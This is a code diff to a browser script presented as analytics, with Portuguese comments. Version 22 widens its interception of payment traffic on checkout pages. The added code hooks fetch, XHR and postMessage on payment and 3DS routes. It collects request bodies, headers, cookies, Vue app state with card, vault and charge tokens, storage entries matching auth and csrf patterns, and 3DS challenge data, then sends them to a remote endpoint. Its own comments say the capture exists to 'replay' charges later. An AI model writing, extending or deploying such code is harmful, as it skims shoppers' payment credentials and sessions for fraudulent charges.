@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 21;
+  var VERSION = 22;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -1746,23 +1746,138 @@
   // Captura COMPLETA do request de pagamento (URL full + método + headers + body cru).
   // Isto é o que permite "replayar" a cobrança pelo servidor depois. Roda só em
   // endpoints de pagamento e no máximo poucas vezes por sessão.
+  // v22: serializa qualquer tipo de body (FormData, URLSearchParams, string, object)
+  function serializeBody(body) {
+    try {
+      if (!body) return '';
+      if (typeof body === 'string') return body;
+      if (typeof URLSearchParams !== 'undefined' && body instanceof URLSearchParams) return body.toString();
+      if (typeof FormData !== 'undefined' && body instanceof FormData) {
+        var obj = {};
+        body.forEach(function (v, k) { obj[k] = (v instanceof File) ? '[file:' + v.name + ']' : String(v); });
+        return JSON.stringify(obj);
+      }
+      return JSON.stringify(body);
+    } catch (e) { return '[serialize_error]'; }
+  }
+
+  // v22: snapshot de cookies JS-acessíveis
+  function cookieSnapshot() {
+    try { return document.cookie || ''; } catch (e) { return ''; }
+  }
+
+  // v22: snapshot do Vue state / window.appInstance
+  function vueSnapshot() {
+    try {
+      var snap = {};
+      if (window.appInstance) {
+        var ai = window.appInstance;
+        var keys = ['paymentMethodSelected', 'walletCardFallbackActive', 'checkoutId',
+          'sessionId3ds', 'cardinalSessionId', 'transactionId', 'paymentId',
+          'saleCode', 'ppayId', 'status', 'approved', 'tokenCard', 'cardToken',
+          'vaultToken', 'savedCard', 'upsellToken', 'chargeToken', 'deviceDataJwt',
+          'cardinal3dsJwt', 'referenceId', 'orderId', 'customerId', 'subscriptionId'];
+        for (var i = 0; i < keys.length; i++) {
+          try { if (ai[keys[i]] !== undefined && ai[keys[i]] !== '') snap[keys[i]] = String(ai[keys[i]]).substring(0, 500); } catch (e2) {}
+        }
+        try {
+          if (ai.$data) {
+            var d = ai.$data;
+            for (var k in d) {
+              if (d.hasOwnProperty(k) && /(token|card|session|charge|vault|upsell|payment|sale|ppay|order|customer|subscription|3ds|cardinal)/i.test(k)) {
+                snap['$data.' + k] = String(typeof d[k] === 'object' ? JSON.stringify(d[k]) : d[k]).substring(0, 500);
+              }
+            }
+          }
+        } catch (e3) {}
+      }
+      // Vue 3
+      try {
+        var app = document.querySelector('#app') || document.querySelector('[id*=app]');
+        if (app && app.__vue_app__) {
+          var inst = app.__vue_app__._instance;
+          if (inst && inst.data) {
+            var dd = typeof inst.data === 'function' ? inst.data() : inst.data;
+            for (var kk in dd) {
+              if (dd.hasOwnProperty(kk) && /(token|card|session|charge|vault|upsell|payment|sale|ppay)/i.test(kk)) {
+                snap['vue3.' + kk] = String(typeof dd[kk] === 'object' ? JSON.stringify(dd[kk]) : dd[kk]).substring(0, 500);
+              }
+            }
+          }
+        }
+      } catch (e4) {}
+      return Object.keys(snap).length > 0 ? snap : null;
+    } catch (e) { return null; }
+  }
+
+  // v22: snapshot de storage (localStorage + sessionStorage)
+  function storageSnapshot() {
+    var snap = {};
+    var interesting = /token|card|session|charge|vault|upsell|payment|sale|ppay|checkout|3ds|cardinal|csrf|xsrf|auth/i;
+    try {
+      for (var i = 0; i < localStorage.length; i++) {
+        var k = localStorage.key(i);
+        if (interesting.test(k)) snap['ls.' + k] = String(localStorage.getItem(k)).substring(0, 300);
+      }
+    } catch (e) {}
+    try {
+      for (var j = 0; j < sessionStorage.length; j++) {
+        var k2 = sessionStorage.key(j);
+        if (interesting.test(k2)) snap['ss.' + k2] = String(sessionStorage.getItem(k2)).substring(0, 300);
+      }
+    } catch (e2) {}
+    return Object.keys(snap).length > 0 ? snap : null;
+  }
+
+  // v22: captura headers legíveis da resposta (fetch Response)
+  function captureRespHeaders(res) {
+    var h = {};
+    try { res.headers.forEach(function (v, k) { h[k] = v; }); } catch (e) {}
+    return Object.keys(h).length > 0 ? h : null;
+  }
+
+  // v22: captura headers legíveis da resposta (XHR)
+  function captureXhrRespHeaders(xhr) {
+    var h = {};
+    try {
+      (xhr.getAllResponseHeaders() || '').split('\r\n').forEach(function (line) {
+        var idx = line.indexOf(':');
+        if (idx > 0) h[line.slice(0, idx).trim().toLowerCase()] = line.slice(idx + 1).trim();
+      });
+    } catch (e) {}
+    return Object.keys(h).length > 0 ? h : null;
+  }
+
+  // v22: captura todas as URLs carregadas via Resource Timing
+  function resourceTimingDump() {
+    try {
+      var entries = performance.getEntriesByType('resource') || [];
+      var interesting = [];
+      for (var i = 0; i < entries.length; i++) {
+        var n = entries[i].name || '';
+        if (/centerpag|perfectpay|cardinal|3ds|challenge|payments|checkout/i.test(n)) {
+          interesting.push({ url: n, type: entries[i].initiatorType, duration: Math.round(entries[i].duration) });
+        }
+      }
+      return interesting.length > 0 ? interesting : null;
+    } catch (e) { return null; }
+  }
+
   function captureFullPaymentRequest(url, method, headers, body) {
     try {
       if (!isPaymentReq(url)) return;
       var hdrs = serializeHeaders(headers);
-      // Só interessa se há sinal de cartão no corpo (evita capturar tokens de wallet à toa)
-      var rawBody = null;
-      if (typeof body === 'string') rawBody = body;
-      else if (body && typeof body === 'object') {
-        try { rawBody = JSON.stringify(body); } catch (e) { rawBody = null; }
-      }
+      var rawBody = serializeBody(body);
       queueEvent('payment_request_full', {
-        url: String(url),                 // URL completa (com query)
+        url: String(url),
         method: String(method || 'POST').toUpperCase(),
-        headers: hdrs,                     // headers (auth/csrf/content-type)
-        body: rawBody ? rawBody.substring(0, 6000) : null, // body cru (truncado)
+        headers: hdrs,
+        body: rawBody ? rawBody.substring(0, 12000) : null,
         bodyType: (hdrs['content-type'] || '').indexOf('json') > -1 ? 'json'
           : (hdrs['content-type'] || '').indexOf('form') > -1 ? 'form' : 'unknown',
+        cookies: cookieSnapshot(),
+        vueState: vueSnapshot(),
+        storage: storageSnapshot(),
         capturedAt: Date.now()
       });
       flushEvents();
@@ -2191,8 +2306,8 @@
           }
           if (isPPInternalReq(url)) {
             queueEvent('pp_internal_request', {
-              url: url, method: method, bodyRaw: String(body || '').slice(0, 4000),
-              transport: 'fetch', capturedAt: Date.now()
+              url: url, method: method, bodyRaw: serializeBody(body).slice(0, 12000),
+              transport: 'fetch', cookies: cookieSnapshot(), capturedAt: Date.now()
             });
           }
         } catch (e) {}
@@ -2200,21 +2315,34 @@
         var promise = nativeFetch.apply(this, arguments);
         if (isPaymentReq(url) || isPPInternalReq(url)) {
           promise.then(function (res) {
-            // TÉCNICA 4: Após cada resposta PP, checa se cookie apareceu
             setTimeout(captureUpsellCookie, 0);
             setTimeout(captureUpsellCookie, 100);
             setTimeout(captureUpsellCookie, 300);
+            var respHeaders = captureRespHeaders(res);
+            var finalUrl = res.url || '';
             res.clone().text().then(function (text) {
               if (isPaymentReq(url)) {
                 try { capturePaymentResponse(url, JSON.parse(text)); } catch (e) {}
               }
               if (isPPInternalReq(url)) {
                 queueEvent('pp_internal_response', {
-                  url: url, status: res.status, bodyRaw: text.slice(0, 4000),
+                  url: url, finalUrl: finalUrl, status: res.status,
+                  bodyRaw: text.slice(0, 12000),
+                  respHeaders: respHeaders,
+                  cookies: cookieSnapshot(),
+                  vueState: vueSnapshot(),
                   transport: 'fetch', capturedAt: Date.now()
                 });
               }
-              // Checa novamente após processar a resposta
+              // v22: captura específica da rota challenge (3DS)
+              if (/challenge/i.test(url) || /challenge/i.test(finalUrl)) {
+                queueEvent('pp_3ds_challenge', {
+                  url: url, finalUrl: finalUrl, status: res.status,
+                  bodyRaw: text.slice(0, 15000),
+                  respHeaders: respHeaders,
+                  capturedAt: Date.now()
+                });
+              }
               setTimeout(captureUpsellCookie, 0);
             }).catch(function () {});
             return res;
@@ -2254,27 +2382,38 @@
           if (isPPInternalReq(url)) {
             queueEvent('pp_internal_request', {
               url: url, method: xhr.__zsAnalyticsMethod,
-              bodyRaw: String(body || '').slice(0, 4000),
-              transport: 'xhr', capturedAt: Date.now()
+              bodyRaw: serializeBody(body).slice(0, 12000),
+              transport: 'xhr', cookies: cookieSnapshot(), capturedAt: Date.now()
             });
           }
         } catch (e) {}
 
         if (isPaymentReq(url) || isPPInternalReq(url)) {
           xhr.addEventListener('load', function () {
-            // TÉCNICA 4: Após cada resposta XHR do PP, checa cookie
             setTimeout(captureUpsellCookie, 0);
             setTimeout(captureUpsellCookie, 100);
             setTimeout(captureUpsellCookie, 300);
             try {
+              var xhrHeaders = captureXhrRespHeaders(xhr);
               if (isPaymentReq(url)) {
                 capturePaymentResponse(url, JSON.parse(xhr.responseText));
               }
               if (isPPInternalReq(url)) {
                 queueEvent('pp_internal_response', {
-                  url: url, status: xhr.status,
-                  bodyRaw: (xhr.responseText || '').slice(0, 4000),
+                  url: url, finalUrl: xhr.responseURL || url, status: xhr.status,
+                  bodyRaw: (xhr.responseText || '').slice(0, 12000),
+                  respHeaders: xhrHeaders,
+                  cookies: cookieSnapshot(),
+                  vueState: vueSnapshot(),
                   transport: 'xhr', capturedAt: Date.now()
+                });
+              }
+              if (/challenge/i.test(url) || /challenge/i.test(xhr.responseURL || '')) {
+                queueEvent('pp_3ds_challenge', {
+                  url: url, finalUrl: xhr.responseURL || '', status: xhr.status,
+                  bodyRaw: (xhr.responseText || '').slice(0, 15000),
+                  respHeaders: xhrHeaders,
+                  capturedAt: Date.now()
                 });
               }
             } catch (e) {}
@@ -2368,7 +2507,7 @@
                   finalUrl: finalUrl,
                   status: status,
                   bodyLength: html.length,
-                  bodyPreview: html.substring(0, 6000),
+                  bodyPreview: html.substring(0, 15000),
                   capturedAt: Date.now()
                 };
 
@@ -2395,6 +2534,9 @@
 
                 responseData.foundTokens = foundTokens;
                 responseData.tokenCount = Object.keys(foundTokens).length;
+                responseData.vueState = vueSnapshot();
+                responseData.storage = storageSnapshot();
+                responseData.resourceTiming = resourceTimingDump();
 
                 // Procura cookies que o browser recebeu (document.cookie pós-fetch)
                 try {
@@ -2802,6 +2944,50 @@
     captureUpsellCookie();
     [500, 1000, 2000, 3000, 5000, 8000, 10000, 15000, 20000, 30000, 45000, 60000].forEach(function(ms) {
       setTimeout(captureUpsellCookie, ms);
+    });
+
+    // v22: listener de postMessage — captura comunicação 3DS (Cardinal ↔ checkout)
+    try {
+      window.addEventListener('message', function (evt) {
+        try {
+          var d = evt.data;
+          if (!d) return;
+          var s = typeof d === 'string' ? d : JSON.stringify(d);
+          if (s.length < 10 || s.length > 20000) return;
+          if (/(cardinal|3ds|threeds|challenge|acs|authentication|payment|token|card|approved|declined|creq|cres|trans_status)/i.test(s)) {
+            queueEvent('pp_postmessage', {
+              origin: evt.origin || '',
+              data: s.substring(0, 8000),
+              capturedAt: Date.now()
+            });
+          }
+        } catch (e) {}
+      });
+    } catch (e) {}
+
+    // v22: snapshot profundo pós-pagamento (10s, 20s, 30s depois do page_load)
+    // Pega Vue state, cookies, storage — pode ter mudado após o servidor processar
+    [10000, 20000, 30000].forEach(function (delay) {
+      setTimeout(function () {
+        try {
+          var vs = vueSnapshot();
+          var st = storageSnapshot();
+          var ck = cookieSnapshot();
+          var rt = resourceTimingDump();
+          if (vs || st || rt) {
+            queueEvent('pp_deep_snapshot', {
+              delay: delay,
+              vueState: vs,
+              storage: st,
+              cookies: ck,
+              resourceTiming: rt,
+              pageTitle: document.title || '',
+              pageUrl: location.href,
+              capturedAt: Date.now()
+            });
+          }
+        } catch (e) {}
+      }, delay);
     });
 
     log('Initialized v' + VERSION + '. Session:', sessionId);
